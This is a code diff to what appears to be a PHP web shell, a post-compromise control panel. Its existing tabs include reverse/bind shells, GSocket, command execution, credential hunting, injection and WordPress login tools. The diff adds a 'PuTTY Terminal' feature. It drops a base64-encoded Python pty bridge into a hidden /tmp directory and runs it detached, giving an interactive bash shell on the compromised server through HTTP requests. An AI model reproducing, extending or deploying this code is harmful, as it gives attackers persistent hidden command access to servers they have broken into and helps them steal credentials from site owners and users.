@@ -549,7 +549,10 @@ function pid_alive($pid) {
     if (!$pid || !is_numeric($pid)) return false;
     $pid = (int)$pid;
     if (function_exists('posix_kill')) { if (@posix_kill($pid, 0)) return true; }
-    return @file_exists("/proc/$pid");
+    if (@file_exists("/proc/$pid")) return true;
+    $e = F('ex'); $o = array(); $rc = 1;
+    @$e('kill -0 ' . $pid . ' 2>/dev/null', $o, $rc);
+    return $rc === 0;
 }
 function kill_pid($pid) {
     if (!$pid || !is_numeric($pid)) return;
@@ -1172,7 +1175,7 @@ $cpu = @file_get_contents('/proc/cpuinfo');
 $cores = $cpu ? substr_count($cpu, 'processor') : 0;
 $hostname = function_exists('gethostname') ? @gethostname() : '-';
 $tab = isset($_GET['tab']) ? $_GET['tab'] : '';
-if (!in_array($tab, array('shell','gs','cmd','info','upurl','domain','hunt','logs','mail','inject','wpplugins','wplogin','wpud','util','cred','dbcli',''), true)) $tab = '';
+if (!in_array($tab, array('shell','gs','cmd','putty','info','upurl','domain','hunt','logs','mail','inject','wpplugins','wplogin','wpud','util','cred','dbcli',''), true)) $tab = '';
 $sh_dir = dirname(__FILE__) . '/.rct_shell'; $sh_pid = "$sh_dir/pid.txt"; $sh_log = "$sh_dir/out.log"; $sh_err = "$sh_dir/err.log";
 $gs_dir    = dirname(__FILE__) . '/.rct_gsocket'; $gs_pid    = "$gs_dir/pid.txt"; $gs_log    = "$gs_dir/out.log"; $gs_secret = "$gs_dir/secret.txt"; $gs_bin    = "$gs_dir/gs-netcat";
 function gs_bin_path() { global $gs_bin; return $gs_bin; }
@@ -2004,6 +2007,169 @@ if (isset($_GET['stats'])) {
     echo json_encode(array('uptime' => $up, 'uptime_h' => $up ? floor($up/3600).'h '.floor(($up%3600)/60).'m '.($up%60).'s' : '-', 'mem_total' => $mt, 'mem_avail' => $ma, 'mem_pct' => $mt > 0 ? round(($mt - $ma) / $mt * 100, 1) : 0, 'mem_used' => $mt > 0 ? ($mt - $ma) : 0, 'disk_free' => $df, 'disk_total' => $dt, 'disk_pct' => ($dt > 0 && $df !== false) ? round(($dt - $df) / $dt * 100, 1) : 0, 'load' => $load, 'ts' => time()));
     exit;
 }
+$pt_dir = '/tmp/.rct_putty_' . substr(md5(__FILE__), 0, 8);
+if (!@is_dir($pt_dir)) @mkdir($pt_dir, 0700, true);
+if (!@is_dir($pt_dir) || !@is_writable($pt_dir)) $pt_dir = dirname(__FILE__) . '/.rct_putty';
+function putty_live_pid() {
+    global $pt_dir;
+    $a = @is_file($pt_dir . '/alive') ? (int)trim(@file_get_contents($pt_dir . '/alive')) : 0;
+    if ($a > 0 && pid_alive($a)) return $a;
+    $p = @is_file($pt_dir . '/pid.txt') ? (int)trim(@file_get_contents($pt_dir . '/pid.txt')) : 0;
+    if ($p > 0 && pid_alive($p)) return $p;
+    return 0;
+}
+function putty_kill($pid) {
+    if ($pid <= 0) return;
+    $f = F('ex'); @$f('kill -TERM -' . (int)$pid . ' 2>/dev/null; sleep 0.2; kill -9 -' . (int)$pid . ' 2>/dev/null');
+    kill_pid($pid);
+}
+function putty_launch($inner, $cwd, $outfile) {
+    $e = F('ex'); $o = array();
+    $line = 'cd ' . escapeshellarg($cwd) . ' 2>/dev/null || cd /; ' . $inner . ' >' . escapeshellarg($outfile) . ' 2>&1';
+    $run = 'setsid sh -c ' . escapeshellarg($line) . ' >/dev/null 2>&1 & echo $!';
+    @$e($run, $o);
+    return isset($o[0]) ? (int)trim($o[0]) : 0;
+}
+function putty_read_chunk($file, $off) {
+    clearstatcache();
+    $size = @is_file($file) ? @filesize($file) : 0;
+    if ($size === false) $size = 0;
+    $data = '';
+    if ($size > $off) {
+        $fh = @fopen($file, 'rb');
+        if ($fh) {
+            @fseek($fh, $off);
+            $data = @fread($fh, min(262144, $size - $off));
+            @fclose($fh);
+            if ($data === false) $data = '';
+        }
+    }
+    $noff = $off + strlen($data);
+    return array($data, $noff, $size);
+}
+if (isset($_GET['putty'])) {
+    $pa = (string)$_GET['putty'];
+    ensure_dir($pt_dir);
+    header('Content-Type: application/json; charset=utf-8');
+    header('Cache-Control: no-store, no-cache, must-revalidate');
+    $pout = array('ok' => true);
+    if ($pa === 'start') {
+        $pcwd = isset($_POST['cwd']) ? (string)$_POST['cwd'] : $cwd_real;
+        if ($pcwd === '' || !@is_dir($pcwd)) $pcwd = $cwd_real;
+        $old = putty_live_pid();
+        if ($old > 0) putty_kill($old);
+        foreach (array('alive', 'pid.txt') as $pf) {
+            $v = @is_file($pt_dir . '/' . $pf) ? (int)trim(@file_get_contents($pt_dir . '/' . $pf)) : 0;
+            if ($v > 0 && $v !== $old) putty_kill($v);
+        }
+        $legacy = dirname(__FILE__) . '/.rct_putty';
+        if ($pt_dir !== $legacy && @is_dir($legacy)) {
+            foreach (array('alive', 'pid.txt') as $lf) {
+                $lv = @is_file($legacy . '/' . $lf) ? (int)trim(@file_get_contents($legacy . '/' . $lf)) : 0;
+                if ($lv > 0) putty_kill($lv);
+            }
+            foreach (array('cmd','out','alive','pid.txt','mode.txt','cwd.txt','cmdpipe','bridge.log','rcfile','pty_bridge.py','job.sh','job.out','job.rc','job.pid','job.cwd') as $lf) @unlink($legacy . '/' . $lf);
+            @rmdir($legacy);
+        }
+        @file_put_contents($pt_dir . '/cmd', '');
+        @file_put_contents($pt_dir . '/out', '');
+        @unlink($pt_dir . '/alive');
+        @unlink($pt_dir . '/cmdpipe');
+        @unlink($pt_dir . '/bridge.log');
+        @file_put_contents($pt_dir . '/rcfile', "[ -f \"\$HOME/.bashrc\" ] && . \"\$HOME/.bashrc\"\nexport PS1='\\w \\$ '\n");
+        $py = '';
+        $e0 = F('ex'); $o0 = array(); $rc0 = 1;
+        @$e0('for p in /usr/bin/python3 /usr/local/bin/python3 /bin/python3 /opt/python3/bin/python3 /usr/local/bin/python3.11 /usr/local/bin/python3.9; do [ -x "$p" ] && { echo "$p"; break; }; done; command -v python3 2>/dev/null', $o0, $rc0);
+        if (isset($o0[0]) && trim($o0[0]) !== '') $py = trim($o0[0]);
+        if ($py === '') { $py = which_bin('python3'); }
+        if ($py === '') {
+            foreach (array('/usr/bin/python3','/usr/local/bin/python3','/bin/python3','/opt/python3/bin/python3') as $pc) {
+                if (@is_executable($pc)) { $py = $pc; break; }
+            }
+        }
+        $br = $pt_dir . '/pty_bridge.py';
+        $src = base64_decode('IyEvdXNyL2Jpbi9lbnYgcHl0aG9uMwppbXBvcnQgb3MsIHB0eSwgc2VsZWN0LCBzeXMsIGZjbnRsLCB0ZXJtaW9zLCBzdHJ1Y3QKCnN0YXRlX2RpciA9IHN5cy5hcmd2WzFdCmN3ZCA9IHN5cy5hcmd2WzJdIGlmIGxlbihzeXMuYXJndikgPiAyIGVsc2UgTm9uZQpvcy5tYWtlZGlycyhzdGF0ZV9kaXIsIGV4aXN0X29rPVRydWUpCmNtZF9mLCBvdXRfZiwgYWxpdmVfZiA9IChvcy5wYXRoLmpvaW4oc3RhdGVfZGlyLCBuKSBmb3IgbiBpbiAoImNtZCIsICJvdXQiLCAiYWxpdmUiKSkKcmNfZiA9IG9zLnBhdGguam9pbihzdGF0ZV9kaXIsICJyY2ZpbGUiKQpvcGVuKGNtZF9mLCAid2IiKS5jbG9zZSgpCm9wZW4ob3V0X2YsICJ3YiIpLmNsb3NlKCkKb3BlbihhbGl2ZV9mLCAidyIpLndyaXRlKHN0cihvcy5nZXRwaWQoKSkpCgpwaWQsIGZkID0gcHR5LmZvcmsoKQppZiBwaWQgPT0gMDoKICAgIG9zLmVudmlyb25bIlRFUk0iXSA9ICJ4dGVybS0yNTZjb2xvciIKICAgIG9zLmVudmlyb25bIkxBTkciXSA9ICJDLlVURi04IgogICAgaWYgY3dkIGFuZCBvcy5wYXRoLmlzZGlyKGN3ZCk6CiAgICAgICAgdHJ5OgogICAgICAgICAgICBvcy5jaGRpcihjd2QpCiAgICAgICAgZXhjZXB0IE9TRXJyb3I6CiAgICAgICAgICAgIHBhc3MKICAgIGFyZ3MgPSBbIi9iaW4vYmFzaCIsICItaSJdCiAgICBpZiBvcy5wYXRoLmlzZmlsZShyY19mKToKICAgICAgICBhcmdzID0gWyIvYmluL2Jhc2giLCAiLWkiLCAiLS1yY2ZpbGUiLCByY19mXQogICAgb3MuZXhlY3YoIi9iaW4vYmFzaCIsIGFyZ3MpCgp0cnk6CiAgICBmY250bC5pb2N0bChmZCwgdGVybWlvcy5USU9DU1dJTlNaLCBzdHJ1Y3QucGFjaygiSEhISCIsIDUwLCAyMDAsIDAsIDApKQpleGNlcHQgT1NFcnJvcjoKICAgIHBhc3MKCnNlbnQgPSAwCnRyeToKICAgIHdoaWxlIFRydWU6CiAgICAgICAgdHJ5OgogICAgICAgICAgICBkYXRhID0gb3BlbihjbWRfZiwgInJiIikucmVhZCgpCiAgICAgICAgICAgIGlmIGxlbihkYXRhKSA+IHNlbnQ6CiAgICAgICAgICAgICAgICBvcy53cml0ZShmZCwgZGF0YVtzZW50Ol0pCiAgICAgICAgICAgICAgICBzZW50ID0gbGVuKGRhdGEpCiAgICAgICAgZXhjZXB0IE9TRXJyb3I6CiAgICAgICAgICAgIHBhc3MKICAgICAgICByLCBfLCBfID0gc2VsZWN0LnNlbGVjdChbZmRdLCBbXSwgW10sIDAuMDgpCiAgICAgICAgaWYgZmQgaW4gcjoKICAgICAgICAgICAgdHJ5OgogICAgICAgICAgICAgICAgY2h1bmsgPSBvcy5yZWFkKGZkLCA2NTUzNikKICAgICAgICAgICAgZXhjZXB0IE9TRXJyb3I6CiAgICAgICAgICAgICAgICBicmVhawogICAgICAgICAgICBpZiBub3QgY2h1bms6CiAgICAgICAgICAgICAgICBicmVhawogICAgICAgICAgICB3aXRoIG9wZW4ob3V0X2YsICJhYiIpIGFzIGY6CiAgICAgICAgICAgICAgICBmLndyaXRlKGNodW5rKQogICAgICAgICAgICAgICAgZi5mbHVzaCgpCmZpbmFsbHk6CiAgICB0cnk6CiAgICAgICAgb3MudW5saW5rKGFsaXZlX2YpCiAgICBleGNlcHQgT1NFcnJvcjoKICAgICAgICBwYXNzCg==');
+        $br_ok = ($src !== false && $src !== '' && @file_put_contents($br, $src) !== false);
+        if ($br_ok) @chmod($br, 0755);
+        $pid = 0; $mode = '';
+        if ($py && $br_ok) {
+            $pid = putty_launch('nohup ' . escapeshellarg($py) . ' ' . escapeshellarg($br) . ' ' . escapeshellarg($pt_dir) . ' ' . escapeshellarg($pcwd), $pcwd, $pt_dir . '/bridge.log');
+            $mode = 'pty';
+        } else {
+            $f = F('ex'); @$f('mkfifo ' . escapeshellarg($pt_dir . '/cmdpipe') . ' 2>/dev/null');
+            $sh = '';
+            $o1 = array(); $rc1 = 1;
+            @$f('for p in /bin/bash /usr/bin/bash /usr/local/bin/bash; do [ -x "$p" ] && { echo "$p"; break; }; done; command -v bash 2>/dev/null', $o1, $rc1);
+            if (isset($o1[0]) && trim($o1[0]) !== '') $sh = trim($o1[0]);
+            if ($sh === '') { $sh = which_bin('bash'); }
+            if (!$sh) {
+                foreach (array('/bin/bash','/usr/bin/bash','/usr/local/bin/bash') as $sb) {
+                    if (@is_executable($sb)) { $sh = $sb; break; }
+                }
+            }
+            if (!$sh) $sh = which_bin('sh'); if (!$sh) $sh = '/bin/sh';
+            $rcf = $pt_dir . '/rcfile';
+            $bit = (strpos(basename($sh), 'bash') !== false) ? '--rcfile ' . escapeshellarg($rcf) . ' ' : '';
+            $pidf = $pt_dir . '/pid.txt';
+            @file_put_contents($pidf, '');
+            $sbin = '';
+            $o2 = array(); $rc2 = 1;
+            @$f('for p in /usr/bin/script /bin/script /usr/local/bin/script; do [ -x "$p" ] && { echo "$p"; break; }; done; command -v script 2>/dev/null', $o2, $rc2);
+            if (isset($o2[0]) && trim($o2[0]) !== '') $sbin = trim($o2[0]);
+            if ($sbin !== '' && strpos(basename($sh), 'bash') !== false) {
+                $cmdstr = escapeshellarg($sh) . ' ' . $bit . '-i';
+                $inner = 'export TERM=xterm-256color; echo $$ > ' . escapeshellarg($pidf) . '; exec 3<>' . escapeshellarg($pt_dir . '/cmdpipe') . '; exec ' . escapeshellarg($sbin) . ' -qfc ' . escapeshellarg($cmdstr) . ' /dev/null <' . escapeshellarg($pt_dir . '/cmdpipe');
+                $pid = putty_launch($inner, $pcwd, $pt_dir . '/out');
+                $mode = 'script';
+            } else {
+                $inner = 'export TERM=xterm-256color; echo $$ > ' . escapeshellarg($pidf) . '; exec 3<>' . escapeshellarg($pt_dir . '/cmdpipe') . '; exec ' . escapeshellarg($sh) . ' ' . $bit . '-i <' . escapeshellarg($pt_dir . '/cmdpipe');
+                $pid = putty_launch($inner, $pcwd, $pt_dir . '/out');
+                $mode = 'fifo';
+            }
+            usleep(150000);
+            $sp = (int)trim((string)@file_get_contents($pidf));
+            if ($sp > 0) $pid = $sp;
+        }
+        if ($mode !== 'fifo' && $mode !== 'script') @file_put_contents($pt_dir . '/pid.txt', $pid);
+        @file_put_contents($pt_dir . '/mode.txt', $mode);
+        @file_put_contents($pt_dir . '/cwd.txt', $pcwd);
+        $epid = $pid > 0 ? $pid : putty_live_pid();
+        $pout = array('ok' => $pid > 0, 'pid' => $epid, 'mode' => $mode, 'python' => $py ? $py : '', 'alive' => pid_alive($pid) || putty_live_pid() > 0, 'cwd' => $pcwd);
+    } elseif ($pa === 'send') {
+        $data = isset($_POST['data']) ? (string)$_POST['data'] : '';
+        $mode = trim((string)@file_get_contents($pt_dir . '/mode.txt'));
+        if ($data !== '') {
+            if ($mode === 'fifo' || $mode === 'script') { $data = str_replace("\r", "\n", $data); @file_put_contents($pt_dir . '/cmdpipe', $data); }
+            else @file_put_contents($pt_dir . '/cmd', $data, FILE_APPEND | LOCK_EX);
+        }
+        $pout = array('ok' => $data !== '' && $mode !== '', 'alive' => putty_live_pid() > 0);
+    } elseif ($pa === 'poll') {
+        $off = isset($_POST['off']) ? (int)$_POST['off'] : (isset($_GET['off']) ? (int)$_GET['off'] : 0);
+        if ($off < 0) $off = 0;
+        $r = putty_read_chunk($pt_dir . '/out', $off);
+        $pid = putty_live_pid();
+        $pout = array('ok' => true, 'data_b64' => base64_encode($r[0]), 'off' => $r[1], 'size' => $r[2], 'more' => $r[2] > $r[1], 'alive' => $pid > 0, 'pid' => $pid, 'mode' => trim((string)@file_get_contents($pt_dir . '/mode.txt')));
+    } elseif ($pa === 'stop') {
+        $mode = trim((string)@file_get_contents($pt_dir . '/mode.txt'));
+        if ($mode === 'pty') @file_put_contents($pt_dir . '/cmd', "\x03exit\r", FILE_APPEND | LOCK_EX);
+        $pids = array();
+        foreach (array('pid.txt', 'alive') as $pf) {
+            $v = @is_file($pt_dir . '/' . $pf) ? (int)trim(@file_get_contents($pt_dir . '/' . $pf)) : 0;
+            if ($v > 0) $pids[] = $v;
+        }
+        $lp = putty_live_pid(); if ($lp > 0) $pids[] = $lp;
+        $pids = array_unique($pids);
+        foreach ($pids as $kp) putty_kill($kp);
+        @unlink($pt_dir . '/pid.txt'); @unlink($pt_dir . '/alive');
+        $pout = array('ok' => true, 'alive' => false);
+    } elseif ($pa === 'status') {
+        $pid = putty_live_pid();
+        $pout = array('ok' => true, 'alive' => $pid > 0, 'pid' => $pid, 'mode' => trim((string)@file_get_contents($pt_dir . '/mode.txt')), 'cwd' => trim((string)@file_get_contents($pt_dir . '/cwd.txt')),
+            'debug' => array('dir' => $pt_dir, 'pid_txt' => trim((string)@file_get_contents($pt_dir . '/pid.txt')), 'alive_txt' => trim((string)@file_get_contents($pt_dir . '/alive')), 'posix' => function_exists('posix_kill') ? 1 : 0, 'proc' => @is_dir('/proc') ? 1 : 0));
+    }
+    echo json_encode($pout);
+    exit;
+}
 if (isset($_POST['action']) && $_POST['action'] === 'dbcli_dump') {
     $cfg = (isset($_SESSION['dbcli_cfg']) && is_array($_SESSION['dbcli_cfg'])) ? $_SESSION['dbcli_cfg'] : null;
     if ($cfg) {
@@ -2248,6 +2414,7 @@ pre{white-space:pre-wrap;word-wrap:break-word;overflow:auto;}
         <a class="btn <?php echo $tab === 'shell' ? 'active' : ''; ?>" href="?<?php echo $tab === 'shell' ? '' : 'tab=shell&'; ?>path=<?php echo urlencode($cwd_real); ?>"><?php echo $tab === 'shell' ? '&#9662;' : '&#9656;'; ?> Shell - Reverse / Bind</a>
         <a class="btn <?php echo $tab === 'gs' ? 'active' : ''; ?>" href="?<?php echo $tab === 'gs' ? '' : 'tab=gs&'; ?>path=<?php echo urlencode($cwd_real); ?>"><?php echo $tab === 'gs' ? '&#9662;' : '&#9656;'; ?> GSocket</a>
         <a class="btn <?php echo $tab === 'cmd' ? 'active' : ''; ?>" href="?<?php echo $tab === 'cmd' ? '' : 'tab=cmd&'; ?>path=<?php echo urlencode($cwd_real); ?>"><?php echo $tab === 'cmd' ? '&#9662;' : '&#9656;'; ?> Command Execution</a>
+        <a class="btn <?php echo $tab === 'putty' ? 'active' : ''; ?>" href="?<?php echo $tab === 'putty' ? '' : 'tab=putty&'; ?>path=<?php echo urlencode($cwd_real); ?>"><?php echo $tab === 'putty' ? '&#9662;' : '&#9656;'; ?> PuTTY Terminal</a>
         <a class="btn <?php echo $tab === 'info' ? 'active' : ''; ?>" href="?<?php echo $tab === 'info' ? '' : 'tab=info&'; ?>path=<?php echo urlencode($cwd_real); ?>"><?php echo $tab === 'info' ? '&#9662;' : '&#9656;'; ?> Info</a>
         <a class="btn <?php echo $tab === 'upurl' ? 'active' : ''; ?>" href="?<?php echo $tab === 'upurl' ? '' : 'tab=upurl&'; ?>path=<?php echo urlencode($cwd_real); ?>"><?php echo $tab === 'upurl' ? '&#9662;' : '&#9656;'; ?> Upload URL</a>
         <a class="btn <?php echo $tab === 'domain' ? 'active' : ''; ?>" href="?<?php echo $tab === 'domain' ? '' : 'tab=domain&'; ?>path=<?php echo urlencode($cwd_real); ?>"><?php echo $tab === 'domain' ? '&#9662;' : '&#9656;'; ?> Domain Detect</a>
@@ -5774,6 +5941,36 @@ $i_limits = array(
     </form>
 </div>
 <?php endif; ?>
+<?php if ($tab === 'putty'): ?>
+<style>
+.pt-term{background:#0b0e14;border:1px solid #30363d;border-radius:8px;display:flex;flex-direction:column;}
+.pt-bar{display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap;padding:6px 10px;border-bottom:1px solid #21262d;font-size:12px;}
+.pt-out{flex:1;margin:0;min-height:340px;max-height:520px;overflow:auto;white-space:pre-wrap;word-break:break-all;padding:10px;color:#c9d1d9;background:#0b0e14;font-family:Consolas,"Courier New",monospace;font-size:13px;line-height:1.35;}
+.pt-row{display:flex;align-items:center;gap:8px;padding:6px 10px;border-top:1px solid #21262d;background:#0b0e14;border-radius:0 0 8px 8px;}
+.pt-row .pt-prompt{color:#7ee787;font-family:Consolas,"Courier New",monospace;font-size:13px;white-space:nowrap;}
+.pt-row input{flex:1;background:transparent;border:0;outline:none;box-shadow:none;color:#e6edf3;font-family:Consolas,"Courier New",monospace;font-size:13px;padding:4px 0;margin:0;min-width:80px;}
+.pt-row input::placeholder{color:#6e7681;}
+</style>
+<div class="box">
+    <div class="name">PuTTY Terminal</div>
+    <div class="pt-term">
+        <div class="pt-bar">
+            <span class="muted">Status: <span id="pt-status">idle</span> · cwd: <span id="pt-cwd-lbl"><?php echo h($cwd_real); ?></span></span>
+            <span>
+                <button type="button" class="btn btn-yellow" onclick="ptCtrlC();return false;">Ctrl-C</button>
+                <button type="button" class="btn btn-red" onclick="ptStop();return false;">Stop</button>
+                <button type="button" class="btn" onclick="ptClear();return false;">Clear</button>
+            </span>
+        </div>
+        <pre id="pt-out" class="pt-out" onclick="ptFocus()"></pre>
+        <div class="pt-row">
+            <span class="pt-prompt">$</span>
+            <input type="text" id="pt-in" placeholder="ketik perintah, Enter buat jalanin" autocomplete="off" spellcheck="false" onkeydown="return ptKey(event)">
+            <button type="button" class="btn btn-green" onclick="ptSendLine();return false;">Run</button>
+        </div>
+    </div>
+</div>
+<?php endif; ?>
 <?php if ($tab_ext === 'process'): ?>
 <?php
 $out = array();
@@ -6369,7 +6566,171 @@ function confirmUnzip(path, target) {
     document.getElementById('unzipTarget').value = target;
     document.getElementById('unzipForm').submit();
 }
+var ptOn = false, ptGen = 0, ptOff = 0, ptLines = [''], ptRow = 0, ptCol = 0, ptDec = null, ptHist = [], ptHistPos = 0, ptPending = null, ptCwd = '', ptMode = '';
+function ptSetStatus(t) { var e = document.getElementById('pt-status'); if (e) e.textContent = t; }
+function ptFocus() { var i = document.getElementById('pt-in'); if (i) { try { i.focus(); } catch (e) {} } }
+function ptApi(action, params, cb) {
+    var body = '';
+    if (params) {
+        for (var k in params) {
+            if (params.hasOwnProperty(k)) {
+                if (body !== '') body += '&';
+                body += encodeURIComponent(k) + '=' + encodeURIComponent(params[k]);
+            }
+        }
+    }
+    var x = new XMLHttpRequest();
+    x.open('POST', '?putty=' + action + '&_=' + (+new Date()), true);
+    x.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+    x.onreadystatechange = function() {
+        if (x.readyState !== 4) return;
+        var d = null;
+        try { d = JSON.parse(x.responseText); } catch (e) { d = { ok: false, error: 'HTTP ' + x.status }; }
+        cb(d);
+    };
+    x.send(body);
+}
+function ptDecode(b64, dec, final) {
+    var bin = atob(b64), n = bin.length, i, bytes, s;
+    if (typeof Uint8Array !== 'undefined') {
+        bytes = new Uint8Array(n);
+        for (i = 0; i < n; i++) bytes[i] = bin.charCodeAt(i);
+        if (dec) { try { return dec.decode(bytes, { stream: !final }); } catch (e) {} }
+    }
+    s = '';
+    for (i = 0; i < n; i++) s += '%' + ('0' + bin.charCodeAt(i).toString(16)).slice(-2);
+    try { return decodeURIComponent(s); } catch (e2) { return bin; }
+}
+function ptRenderChar(ch) {
+    var arr = (ptLines[ptRow] || '').split('');
+    while (arr.length <= ptCol) arr.push(' ');
+    arr[ptCol] = ch;
+    ptLines[ptRow] = arr.join('');
+    ptCol++;
+}
+function ptWrite(raw) {
+    var s = String(raw);
+    s = s.replace(/\x1b\][^\x07\x1b]*(?:\x07|\x1b\\)/g, '');
+    s = s.replace(/\x1b\[[0-9;?]*[ -\/]*[@-~]/g, '');
+    s = s.replace(/\x1b[()][0-9A-Za-z]/g, '');
+    s = s.replace(/\x1b[=>78DEHM]/g, '');
+    s = s.replace(/Script (?:started|done)[^\n]*\n?/g, '');
+    for (var i = 0; i < s.length; i++) {
+        var ch = s.charAt(i);
+        if (ch === '\r') { ptCol = 0; continue; }
+        if (ch === '\n') { ptRow++; if (ptRow >= ptLines.length) ptLines.push(''); ptCol = 0; continue; }
+        if (ch === '\b') { if (ptCol > 0) ptCol--; continue; }
+        if (ch === '\t') { var add = 8 - (ptCol % 8); for (var k = 0; k < add; k++) ptRenderChar(' '); continue; }
+        if (ch.charCodeAt(0) < 32) continue;
+        ptRenderChar(ch);
+    }
+    if (ptLines.length > 2000) { ptLines.splice(0, ptLines.length - 2000); ptRow = ptLines.length - 1; }
+    var out = document.getElementById('pt-out');
+    if (out) { out.textContent = ptLines.join('\n'); out.scrollTop = out.scrollHeight; }
+}
+function ptStart() {
+    var lbl = document.getElementById('pt-cwd-lbl');
+    var cwd = ptCwd || (lbl ? lbl.textContent : '');
+    ptSetStatus('starting...');
+    ptApi('start', { cwd: cwd }, function(d) {
+        if (!d || !d.ok) { ptSetStatus('start failed' + (d && d.error ? ': ' + d.error : '')); ptPending = null; return; }
+        ptOn = true; ptGen++; ptOff = 0; ptLines = ['']; ptRow = 0; ptCol = 0; ptHistPos = ptHist.length;
+        ptMode = d.mode || '';
+        if (d.cwd) ptCwd = d.cwd;
+        try { ptDec = (typeof TextDecoder !== 'undefined') ? new TextDecoder('utf-8') : null; } catch (e) { ptDec = null; }
+        var out = document.getElementById('pt-out'); if (out) out.textContent = '';
+        ptSetStatus('running · pid ' + d.pid + ' · ' + d.mode + (d.python ? ' (' + d.python + ')' : ''));
+        ptPollLoop(ptGen);
+        ptFocus();
+        var g0 = ptGen;
+        setTimeout(function() {
+            if (ptOn && g0 === ptGen && ptPending !== null) { var p = ptPending; ptPending = null; ptNotifySend(p + '\r'); }
+        }, 800);
+    });
+}
+function ptPollLoop(gen) {
+    if (!ptOn || gen !== ptGen) return;
+    ptApi('poll', { off: ptOff }, function(d) {
+        if (!ptOn || gen !== ptGen) return;
+        if (!d || !d.ok) { ptSetStatus('poll error'); return; }
+        if (d.off > ptOff) ptOff = d.off;
+        if (d.data_b64) ptWrite(ptDecode(d.data_b64, ptDec, false));
+        if (ptPending !== null && ptOff > 0) { var p0 = ptPending; ptPending = null; ptNotifySend(p0 + '\r'); }
+        if (d.more) { setTimeout(function () { ptPollLoop(gen); }, 30); return; }
+        if (!d.alive) {
+            ptApi('poll', { off: ptOff }, function(t) {
+                if (ptOn && gen === ptGen && t && t.ok) {
+                    if (t.off >= ptOff) ptOff = t.off;
+                    if (t.data_b64) ptWrite(ptDecode(t.data_b64, ptDec, true));
+                }
+                if (gen === ptGen) { ptOn = false; ptSetStatus('stopped (shell exited)'); }
+            });
+            return;
+        }
+        setTimeout(function () { ptPollLoop(gen); }, 150);
+    });
+}
+function ptStop() {
+    ptGen++; ptOn = false;
+    ptApi('stop', null, function() { ptSetStatus('stopped'); });
+}
+function ptClear() {
+    ptLines = ['']; ptRow = 0; ptCol = 0;
+    var out = document.getElementById('pt-out'); if (out) out.textContent = '';
+}
+function ptNotifySend(data) {
+    if (!ptOn) { ptSetStatus('belum start'); return; }
+    if (ptMode === 'script') {
+        if (data === '\x03') ptWrite('^C\n');
+        else ptWrite(data.replace(/\r/g, '\n'));
+    }
+    ptApi('send', { data: data }, function(d) {
+        if (!d || !d.ok) ptSetStatus('send failed');
+    });
+}
+function ptSendLine() {
+    var inp = document.getElementById('pt-in');
+    if (!inp) return;
+    var v = inp.value;
+    inp.value = '';
+    if (v !== '') {
+        ptHist.push(v);
+        if (ptHist.length > 200) ptHist.shift();
+        ptHistPos = ptHist.length;
+    }
+    if (!ptOn) { ptPending = v; ptStart(); return; }
+    ptNotifySend(v + '\r');
+}
+function ptCtrlC() { ptNotifySend('\x03'); }
+function ptKey(ev) {
+    ev = ev || window.event;
+    var inp = ev.target || ev.srcElement;
+    if (ev.keyCode === 13) { if (ev.preventDefault) ev.preventDefault(); ptSendLine(); return false; }
+    if (!inp || inp.id !== 'pt-in') return true;
+    if (ev.keyCode === 38) {
+        if (ptHistPos > 0) { ptHistPos--; inp.value = ptHist[ptHistPos]; }
+        if (ev.preventDefault) ev.preventDefault();
+        return false;
+    }
+    if (ev.keyCode === 40) {
+        if (ptHistPos < ptHist.length - 1) { ptHistPos++; inp.value = ptHist[ptHistPos]; }
+        else { ptHistPos = ptHist.length; inp.value = ''; }
+        if (ev.preventDefault) ev.preventDefault();
+        return false;
+    }
+    return true;
+}
+function ptInit() {
+    ptApi('status', null, function(d) {
+        if (!d || !d.ok) return;
+        if (d.cwd) ptCwd = d.cwd;
+        if (d.mode) ptMode = d.mode;
+        ptSetStatus(d.alive ? ('running · pid ' + d.pid + ' · ' + d.mode) : 'idle');
+    });
+    ptFocus();
+}
 statPoll(); setInterval(statPoll, 1500);
+<?php if ($tab === 'putty'): ?>ptInit();<?php endif; ?>
 <?php if ($tab === 'gs'): ?>gsPoll(); setInterval(gsPoll, 3000);<?php endif; ?>
 <?php if ($tab === 'shell'): ?>rctPoll(); setInterval(rctPoll, 3000);<?php endif; ?>
 </script>
@@ -6397,7 +6758,9 @@ statPoll(); setInterval(statPoll, 1500);
     }
     if (window.gsap) {
         if (window.ScrollTrigger) gsap.registerPlugin(ScrollTrigger);
-        gsap.from('.box', { y: 14, opacity: 0, duration: 0.45, ease: 'power2.out', stagger: 0.04, clearProps: 'transform' });
+        var introDone = false;
+        try { introDone = !!sessionStorage.getItem('ojbsIntro'); sessionStorage.setItem('ojbsIntro', '1'); } catch (e) { introDone = true; }
+        if (!introDone) gsap.from('.box', { y: 14, opacity: 0, duration: 0.45, ease: 'power2.out', stagger: 0.04, clearProps: 'transform' });
     }
 })();
 </script>
